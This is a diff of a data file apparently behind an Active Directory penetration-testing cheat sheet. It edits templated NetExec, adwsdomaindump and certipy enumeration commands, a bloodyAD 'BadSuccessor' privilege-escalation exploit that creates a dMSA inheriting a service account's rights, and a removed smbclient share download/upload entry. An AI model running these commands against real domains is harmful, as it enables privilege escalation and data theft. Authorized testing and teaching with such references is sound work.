@@ -494,7 +494,7 @@ adwsdomaindump -u '{{DOMAIN}}.{{ROOTDNS}}\\{{USERNAME}}' -p '{{PASSWORD}}' -n '{
 - legacy
 - vault
 - password
-- logonscrip`
+- logonscript`
                     },
                     {
                         "description": "LDAPDomaindump over LDAP/LDAPS",
@@ -552,11 +552,14 @@ nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M gpp_autologin -M gpp_pa
 nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M tombstone -o ACTION=query`
                     },
                     {
-                        "description": "BadSuccessor",
-                        "command": `# 1. LDAP: BadSuccessor (needs a 2025 DC) and pre-2000 computer accounts
-nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M badsuccessor -M pre2k
+                        "description": "BadSuccessor & pre2k",
+                        "command": `# 1. Retrieve all available pre2k accounts
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M pre2k -o ALL=True
 
-# 1a. BadSuccessor exploit: create a dMSA in an OU you control
+# 2. LDAP: BadSuccessor (needs a 2025 DC) and pre-2000 computer accounts
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M badsuccessor
+
+# 2a. BadSuccessor exploit: create a dMSA in an OU you control
 # that inherits the rights of the target account (svc_deploy)
 bloodyAD -k ccache=./ryan.ccache -u ryan.brooks --dc-ip {{RHOST}} --host {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -d {{DOMAIN}}.{{ROOTDNS}} add badsuccessor -t "CN=svc_deploy,OU=ServiceAccounts,DC={{DOMAIN}},DC={{ROOTDNS}}" --ou "OU=DMSAHolder,DC={{DOMAIN}},DC={{ROOTDNS}}" pentest_dmsa`
                     },
@@ -586,7 +589,7 @@ certipy find -u '{{USERNAME}}@{{DOMAIN}}.{{ROOTDNS}}' -p '{{PASSWORD}}' -dc-ip {
                 code_language: synt_bash,
             },
             {
-                title: "Authenticated share enumeration (nxc, nxc_perm.py, smbclient)",
+                title: "Authenticated share enumeration (nxc, nxc_perm.py)",
                 description: "List, spider and download your accessible shares; check permissions.",
                 code: ``,
                 code_language: synt_bash,
@@ -604,23 +607,6 @@ nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --shares -M 'spider_plus' 
                         "command": `# 1. Test for write access on files/folders in all read-permission shares
 nxc_perm.py smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --depth 3 --writable
 nxc_perm.py smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --depth 3 --dirs --writable `
-                    },
-                    {
-                        "description": "smbclient - browse, download & upload",
-                        "command": `# 1. Connect to a share
-smbclient //{{RHOST}}/{{SHARE}} -U '{{USERNAME}}'%'{{PASSWORD}}'
-
-# 2. Optional: download the share recursively
-recurse ON;
-prompt OFF;
-mget *;
-
-# 3. Optional: download a single file (inside the smbclient session)
-get <file.txt>
-
-# 4. Optional: upload a single file to the share (inside the smbclient session)
-put <file.txt>
-`
                     },
                 ]
             },
